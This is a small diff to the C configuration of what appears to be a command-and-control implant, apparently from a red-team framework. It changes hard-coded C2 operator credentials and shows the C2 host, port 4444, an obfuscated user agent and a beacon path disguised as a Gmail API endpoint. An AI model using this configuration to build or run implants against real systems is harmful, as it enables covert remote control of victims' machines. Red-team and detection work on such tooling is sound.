@@ -255,8 +255,8 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MAX_RETRIES 3
 #define C2_HOST "192.168.122.1"
 #define LC2_HOST L"192.168.122.1"
-#define C2_USER "operator_jq81whcp"
-#define C2_PASS "i*SdX)HN@lTfY+sNCEe1"
+#define C2_USER "operator_j9pswn5j"
+#define C2_PASS "tYyx*MQYXZMum5G-aOET"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/gmail/v1/users/lazyown_auto"
